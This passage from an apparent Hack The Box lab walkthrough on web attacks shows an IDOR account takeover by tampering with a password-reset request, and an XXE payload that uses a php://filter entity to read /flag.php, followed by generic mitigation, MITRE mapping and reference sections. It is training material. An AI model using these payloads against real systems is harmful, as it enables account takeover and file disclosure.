+We got a different token – that’s ‘a.corrales’ token. Let’s keep that for now and
+proceed with the proxy, hitting ‘forward’:
+
+We got to another request – directed to ‘/reset.php’ . in it – a POST request with
+the parameters ‘uid’ – which is our ‘htb-student’ uid, ‘htb-student’ token. And
+the new password.
+
+Let’s change the ‘uid’ to 52, the token to ‘a.corrales’ we obtained from the
+repeater, and change the method to GET (remember – right click the request
+→  Change request method):
+
+[img: Figure 41.1 — Lab execution and output verification (Page 41)]
+Figure 41.1 — Lab execution and output verification (Page 41)
+
+[img: Figure 41.2 — Lab execution and output verification (Page 41)]
+Figure 41.2 — Lab execution and output verification (Page 41)
+
+When all is ready, let’s enter ‘Forward’:
+
+‘Password changed successfully’.
+Let’s set the interceptor off, logout and login to ‘a.corrales’ with the new
+password: ‘a.corrales:jonsnow’
+
+[img: Figure 42.1 — Lab execution and output verification (Page 42)]
+Figure 42.1 — Lab execution and output verification (Page 42)
+
+[img: Figure 42.2 — Lab execution and output verification (Page 42)]
+Figure 42.2 — Lab execution and output verification (Page 42)
+
+*note – for this screenshot I disabled the password field hide characters via
+web developer tools, for clarity. *
+
+And we are in. we can immediately observe that a.corrales as administrator has
+the option to add event.
+Let’s set the interceptor on and click on ‘ADD EVENT’, we will send the
+intercepted request to the repeater, and observe the response:
+
+[img: Figure 43.1 — Lab execution and output verification (Page 43)]
+Figure 43.1 — Lab execution and output verification (Page 43)
+
+[img: Figure 43.2 — Lab execution and output verification (Page 43)]
+Figure 43.2 — Lab execution and output verification (Page 43)
+
+We can see in the response line 19 – that the event addition uses xml function.
+Let’s go back to the proxy and hit ‘Forward’:
+
+Keeping the interceptor on, let’s fill some details and Submit:
+
+[img: Figure 44.1 — Lab execution and output verification (Page 44)]
+Figure 44.1 — Lab execution and output verification (Page 44)
+
+[img: Figure 44.2 — Lab execution and output verification (Page 44)]
+Figure 44.2 — Lab execution and output verification (Page 44)
+
+[img: Figure 44.3 — Lab execution and output verification (Page 44)]
+Figure 44.3 — Lab execution and output verification (Page 44)
+
+We can see the details of the event in the request body. Let’s send that to the
+repeater:
+
+We can see the name tag ‘winterfell victory parade’ is being displayed in the
+response as well.
+
+We will proceed in the same manner as ‘Local File Disclosure’ module –
+injecting the xml instead of the name tag value to extract the ‘/flag.php’:
+<!DOCTYPE name [
+<!ENTITY company SYSTEM “php://filter/convert.base64-
+encode/resource=/flag.php”>
+]>
+
+And in ‘name’ tag – we will place:
+&company;
+
+[img: Figure 45.1 — Lab execution and output verification (Page 45)]
+Figure 45.1 — Lab execution and output verification (Page 45)
+
+[img: Figure 45.2 — Lab execution and output verification (Page 45)]
+Figure 45.2 — Lab execution and output verification (Page 45)
+
+The marked output on the response window – that’s the base64 encoded
+flag.php – let’s decode it:
+
+[img: Figure 46.1 — Lab execution and output verification (Page 46)]
+Figure 46.1 — Lab execution and output verification (Page 46)
+
+## Enterprise Defense & Mitigation Blueprint
+
+To neutralize the attack vectors demonstrated throughout this module, security engineers and infrastructure administrators should implement layered defense-in-depth controls:
+
+- Principle of Least Privilege (PoLP): Strictly segregate administrative rights, isolate service accounts into managed domains (gMSAs), and strip unnecessary capabilities (`CAP_SETUID`, `SeImpersonatePrivilege`).
+
+- Input Validation & Parameterization: Neutralize command injection, LFI, and parameter tampering at the source by utilizing strict type allowlists, parameterized ORMs, and secure input sanitization.
+
+- Network Boundary Segmentation: Isolate sensitive internal management ports (SSH, WinRM, SMB, RDP, SQL) behind bastion hosts and multi-factor VPN gateways with network-level microsegmentation.
+
+- Telemetry & Threat Detection: Forward audit logs (Sysmon, Windows Event Logs, Linux Auditd, Zeek) to a centralized SIEM with behavioral rules targeting anomalous process spawning (`cmd.exe` from `w3wp.exe`, unexpected SUID execution, or mass port probing).
+
+## MITRE ATT&CK Mapping & Threat Matrix
+
+| Security Domain | Mapping Specification |
+
+| Primary Tactic | Enterprise Penetration Testing & Adversary Simulation |
+
+| Mitre Techniques | T1190, T1552, T1566 |
+
+| Common Weakness Enumerations | CWE-352, CWE-639, CWE-918 |
+
+### Adversary Tradecraft & Technique Breakdown
+
+| Technique ID | Technique Name | Tactic | Applied Offensive / Defensive Context |
+
+| T1190 | Exploit Public-Facing Application | Initial Access | Targeting web vulnerabilities (CSRF, SSRF, XXE, IDOR) |
+
+| T1552 | Unsecured Credentials | Credential Access | Exploiting IDOR to access sensitive user records |
+
+| T1566 | Phishing | Initial Access | Leveraging CSRF to force state-changing actions on authenticated users |
+
+### Identified Common Weakness Enumerations (CWE)
+
+- [CWE-352 : Cross-Site Request Forgery (CSRF)](https://cwe.mitre.org/data/definitions/352.html)
+
+- [CWE-639 : Authorization Bypass Through User-Controlled Key (IDOR)](https://cwe.mitre.org/data/definitions/639.html)
+
+- [CWE-918 : Server-Side Request Forgery (SSRF)](https://cwe.mitre.org/data/definitions/918.html)
+
+## Detection Engineering & Defensive Countermeasures
+
+Modern enterprise security programs must implement proactive, layered defense-in-depth controls to detect and mitigate the techniques covered in this module:
+
+- Enforce anti-CSRF tokens with cryptographic validation and set `SameSite=Lax` or `SameSite=Strict` on session cookies.
+
+- Implement indirect reference maps or GUIDs to prevent direct object enumeration in IDOR-susceptible endpoints.
+
+- Deploy Web Application Firewalls (WAF) to inspect request anomalies and enforce strict input boundaries.
+
+## Authoritative References & Recommended Reading
+
+- [HTB Academy: Web Attacks](https://academy.hackthebox.com/module/134) — Official Hack The Box curriculum track
+
+- [OWASP Cross-Site Request Forgery Prevention Cheat Sheet](https://cheatsheetseries.owasp.org/cheatsheets/Cross-Site_Request_Forgery_Prevention_Cheat_Sheet.html) — Standard CSRF defense
+
+- [PortSwigger: Insecure Direct Object References (IDOR)](https://portswigger.net/web-security/access-control/idor) — Web Security Academy IDOR labs
+
+- [RFC 6454: The Web Origin Concept](https://www.ietf.org/rfc/rfc6454.txt) — Technical foundation of browser same-origin policies
+
+ Fast Lab Solutions & Flags Summary Cheatsheet Component 
+
+Exercise Summary
+
+### Questions & Targets Summary
+
+        Quick reference table of questions, target commands, and checkpoints covered in this module.
+      
+
+0 Questions
+
+| Page / # | Lab Question | Flag / Answer | Walkthrough |
+
+ Bottom Series Next/Previous Controls 
+
+← Previous in series HTB Labs: Part 29 - File Upload Attacks - Full Solutions
+Next in series → HTB Labs: Part 31 - Session Security - Full Solutions
